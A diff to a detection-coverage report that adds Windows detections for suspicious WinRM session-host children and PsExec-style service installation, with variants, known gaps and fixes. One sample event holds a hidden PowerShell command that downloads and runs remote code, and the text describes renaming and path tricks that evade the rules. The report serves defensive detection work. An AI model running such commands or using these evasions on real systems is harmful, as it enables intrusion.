@@ -9,11 +9,12 @@ Each detection with a behaviour spec (`behavior.yml` beside its rule) lists the 
 
 CI fails when a gap appears that the spec does not list, when a listed gap closes (the spec must then say `fires`), and when an exclusion fires.
 
-**137 variants over 20 detections: 59 proven for every event, 41 known gaps, 37 exclusions proven quiet.**
+**150 variants over 22 detections: 67 proven for every event, 45 known gaps, 38 exclusions proven quiet.**
 
 | Detection | Variants | Proven | Known gaps | Exclusions proven quiet |
 |---|---:|---:|---:|---:|
 | [T1003.001_lsass_memory_access](#t1003001-suspicious-process-access-to-lsass-memory) | 24 | 15 | 2 | 7 |
+| [T1021.006_wsmprovhost_suspicious_child](#t1021006-suspicious-child-process-of-a-winrm-session-host) | 5 | 3 | 2 | 0 |
 | [T1039_decoy_document_beacon](#t1039-deception---decoy-document-opened-beacon-requested) | 7 | 1 | 5 | 1 |
 | [T1046_decoy_service_interaction](#t1046-deception---interaction-with-a-decoy-network-service) | 7 | 3 | 0 | 4 |
 | [T1053.005_powershell_scheduled_task_creation](#t1053005-scheduled-task-registered-via-powershell-scheduledtasks-cmdlets) | 12 | 2 | 10 | 0 |
@@ -25,6 +26,7 @@ CI fails when a gap appears that the spec does not list, when a listed gap close
 | [T1552.001_honey_file_access](#t1552001-deception---honey-credentials-file-opened) | 5 | 1 | 0 | 4 |
 | [T1558.003_honey_spn_ticket_request](#t1558003-deception---service-ticket-requested-for-a-honey-spn-account) | 4 | 2 | 0 | 2 |
 | [T1558.003_kerberoasting_rc4_tgs](#t1558003-kerberoasting---rc4-service-ticket-requested-for-user-account) | 5 | 2 | 0 | 3 |
+| [T1569.002_suspicious_service_installation](#t1569002-suspicious-service-installation-psexec-style--command-services) | 8 | 5 | 2 | 1 |
 | [T1595.003_decoy_web_path_request](#t1595003-deception---decoy-web-path-requested) | 7 | 1 | 5 | 1 |
 | [T1685.005_event_log_clearing](#t1685005-windows-event-log-clearing-via-command-line) | 12 | 5 | 7 | 0 |
 | [T1685.005_security_log_cleared](#t1685005-security-audit-log-cleared-event-1102) | 1 | 1 | 0 | 0 |
@@ -123,6 +125,54 @@ Sources:
 - [mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint): Microsoft Learn, Microsoft Defender for Endpoint (the endpoint sensor that runs on an onboarded Windows host)
 - [netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat): Microsoft Learn, netstat (-b displays the executable involved in creating each connection or listening port)
 - [azure-agent](https://learn.microsoft.com/azure/virtual-machines/extensions/agent-windows): Microsoft Learn, Azure Windows VM Agent (CollectGuestLogs.exe collects logs automatically on every Azure virtual machine)
+
+## T1021.006 Suspicious Child Process of a WinRM Session Host
+
+**Behaviour.** A command sent to the host over WinRM starts a program under the process that hosts the session: wsmprovhost.exe for PowerShell remoting, winrshost.exe for winrs.
+
+[`T1021.006_wsmprovhost_suspicious_child`](../detect/detections/T1021.006_wsmprovhost_suspicious_child/) · [spec](../detect/detections/T1021.006_wsmprovhost_suspicious_child/behavior.yml) · [rule](../detect/detections/T1021.006_wsmprovhost_suspicious_child/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The command interpreter under the session host | fires | **proven** for every event |
+| PowerShell with an encoded command under the session host | fires | **proven** for every event |
+| A signed proxy binary under the session host | fires | **proven** for every event |
+| Another program under the session host | known gap | slips past (event below) |
+| PowerShell with its command in the clear | known gap | slips past (event below) |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*Another program under the session host*
+
+```text
+CommandLine: whoami.exe /all
+Image:       C:\Windows\System32\whoami.exe
+ParentImage: C:\Windows\System32\wsmprovhost.exe
+```
+
+*PowerShell with its command in the clear*
+
+```text
+CommandLine: powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/s')"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentImage: C:\Windows\System32\wsmprovhost.exe
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The command interpreter under the session host.** A command line sent over WinRM, as opposed to a cmdlet, is carried out by cmd under the process that hosts the session [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)].
+- **PowerShell with an encoded command under the session host.** A stager sent over PowerShell remoting starts a second PowerShell with its script as an encoded command, as the public recording of one shows [[otrf-psremoting](https://github.com/OTRF/Security-Datasets)].
+- **A signed proxy binary under the session host.** rundll32, regsvr32, mshta, certutil and bitsadmin run or fetch code for whoever starts them, and none of them is part of administering a host over remoting [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)].
+- **Another program under the session host.** Whoever holds the session starts any program in it: one of Windows' own, or a tool copied to the target first [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)]. *Gap:* The rule names the command interpreter, encoded PowerShell and five proxy binaries. Every other child of the session host is also the daily work of administrators who use remoting. *Fix:* Nothing in one process record tells the two apart. The session's source does: the network logon on the target at that moment (Security 4624, type 3) and whether its address is a host administrators work from.
+- **PowerShell with its command in the clear.** A second PowerShell started in the session with -Command or -File runs the same script as an encoded one [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)]. *Gap:* The rule reads a PowerShell child only when its command is encoded. *Fix:* Script block logging (event 4104) on the target records the script whatever started it, and the session's source tells an administrator's host from another.
+
+</details>
+
+Sources:
+
+- [attack-winrm](https://attack.mitre.org/techniques/T1021/006/): MITRE ATT&CK T1021.006, Windows Remote Management
+- [winrm](https://learn.microsoft.com/en-us/windows/win32/winrm/portal): Microsoft Learn, Windows Remote Management
+- [otrf-psremoting](https://github.com/OTRF/Security-Datasets): OTRF Security Datasets, an Empire stager launched through PowerShell remoting (wsmprovhost.exe starting PowerShell with an encoded command)
 
 ## T1039 Deception - Decoy Document Opened (Beacon Requested)
 
@@ -691,6 +741,64 @@ Sources:
 
 - [event-4769](https://learn.microsoft.com/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769): Microsoft Learn, 4769(S, F) A Kerberos service ticket was requested (encryption types 0x1, 0x3, 0x11, 0x12, 0x17, 0x18; status 0x0)
 - [attack-kerberoasting](https://attack.mitre.org/techniques/T1558/003/): MITRE ATT&CK, T1558.003 Kerberoasting
+
+## T1569.002 Suspicious Service Installation (PsExec-style / Command Services)
+
+**Behaviour.** The Service Control Manager records a new service (System event 7045) installed to run a command on the host or to start a program that was dropped there: the service's command is the command interpreter or PowerShell, or its program is a remote-execution tool's own service component in the Windows folder, or it sits in a folder any user can write or is started over the ADMIN$ share.
+
+[`T1569.002_suspicious_service_installation`](../detect/detections/T1569.002_suspicious_service_installation/) · [spec](../detect/detections/T1569.002_suspicious_service_installation/behavior.yml) · [rule](../detect/detections/T1569.002_suspicious_service_installation/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The command interpreter as the service's command | fires | **proven** for every event |
+| PowerShell as the service's command | fires | **proven** for every event |
+| A remote-execution tool under its own service name | fires | **proven** for every event |
+| Impacket psexec with the names it makes up | fires | **proven** for every event |
+| A program in a folder any user can write, or started over ADMIN$ | fires | **proven** for every event |
+| A remote-execution tool told which names to use | known gap | slips past (event below) |
+| A program copied into System32 and installed under a name of the caller's | known gap | slips past (event below) |
+| Defender's own kernel driver | stays quiet | **proven** for every event |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*A remote-execution tool told which names to use*
+
+```text
+EventID:       7045
+ImagePath:     %SystemRoot%\WinSystemHelper.exe
+Provider_Name: Service Control Manager
+ServiceName:   WinSystemHelper
+```
+
+*A program copied into System32 and installed under a name of the caller's*
+
+```text
+EventID:       7045
+ImagePath:     C:\Windows\System32\wintelsvc.exe
+Provider_Name: Service Control Manager
+ServiceName:   WinTelemetrySvc
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The command interpreter as the service's command.** A service whose command is cmd or %COMSPEC% runs whatever follows /c as SYSTEM and needs no file on the host [[cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd)]; it is how a command is run through the service control manager with nothing dropped [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)].
+- **PowerShell as the service's command.** The service's command is Windows PowerShell or PowerShell 7 with its script on the command line, which again leaves no file on the host [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)].
+- **A remote-execution tool under its own service name.** PsExec installs its service component as PSEXESVC unless it is told another name [[psexec](https://learn.microsoft.com/sysinternals/downloads/psexec)]; PAExec, RemCom and CSExec, which work the same way, install theirs under names that start with PAExec, RemComSvc and csexecsvc. Each drops the component into the Windows folder through ADMIN$.
+- **Impacket psexec with the names it makes up.** Impacket's psexec uploads its service component through ADMIN$ under eight random letters and installs it under a random service name when it is given neither [[impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py)].
+- **A program in a folder any user can write, or started over ADMIN$.** The service starts an executable from a temporary folder, a user's AppData or Downloads, ProgramData or the Public profile, or names it by its path on an ADMIN$ share; no product installs its service there.
+- **A remote-execution tool told which names to use.** PsExec creates its service under the name given with -r [[psexec](https://learn.microsoft.com/sysinternals/downloads/psexec)], and Impacket's psexec takes the service name and the name of the uploaded executable as options [[impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py)]. The component still lands in the Windows folder through ADMIN$; only its names are the caller's. Three services installed that way on a lab host were read by the shadow and not by the rule (purple/evasion_board/azure-20261210-service). *Gap:* The rule knows these tools by their default service names, and Impacket's executable by its eight random letters. *Fix:* Read any executable a new service starts directly from the Windows folder, whatever its name; the system's own services live in System32 and products install theirs under Program Files.
+- **A program copied into System32 and installed under a name of the caller's.** sc.exe takes a remote server and any path as the new service's program [[attack-service-execution](https://attack.mitre.org/techniques/T1569/002/)], and an administrator of the target can first copy that program anywhere on it over an administrative share. Placed in System32, it sits where the system's own services are. *Gap:* Nothing in the record sets it apart from a service of Windows itself; the name and the file are the caller's. *Fix:* No pattern over one 7045 record closes it. A first-seen service name or program per host does, and so does the file's creation in System32 over the network (Sysmon event 11 by the System process).
+- **Defender's own kernel driver.** Defender installs its kernel drivers as services from its Definition Updates and Platform folders under ProgramData, which only Defender and SYSTEM can write [[otrf-defender-driver](https://github.com/OTRF/Security-Datasets)]. *Why quiet:* filter_defender_driver leaves out a .sys file two folders below either of them, each part a plain name with no blank, quote or slash, so a command line cannot be written to fit it. One that fitted the filter as it stood (it started under the Platform folder, climbed out with forward slashes and ended in .sys) was started by Windows on a lab host and ran cmd.exe (purple/evasion_board/azure-20261210-service).
+
+</details>
+
+Sources:
+
+- [attack-service-execution](https://attack.mitre.org/techniques/T1569/002/): MITRE ATT&CK T1569.002, Service Execution (commands and payloads run through the service control manager; PsExec and sc.exe take a remote server)
+- [cmd](https://learn.microsoft.com/windows-server/administration/windows-commands/cmd): Microsoft Learn, cmd (/c carries out the command and exits)
+- [psexec](https://learn.microsoft.com/sysinternals/downloads/psexec): Microsoft Learn, Sysinternals PsExec (-r gives the name of the remote service to create)
+- [otrf-defender-driver](https://github.com/OTRF/Security-Datasets): OTRF Security Datasets, empire_schtasks_creation_execution_elevated_user (a host's record of Defender installing its MpKslDrv driver from its Definition Updates folder)
+- [impacket-psexec](https://github.com/fortra/impacket/blob/master/examples/psexec.py): Impacket, examples/psexec.py (-service-name and -remote-binary-name; a random service name and a random eight-letter executable when they are not given, uploaded through ADMIN$)
 
 ## T1595.003 Deception - Decoy Web Path Requested
 
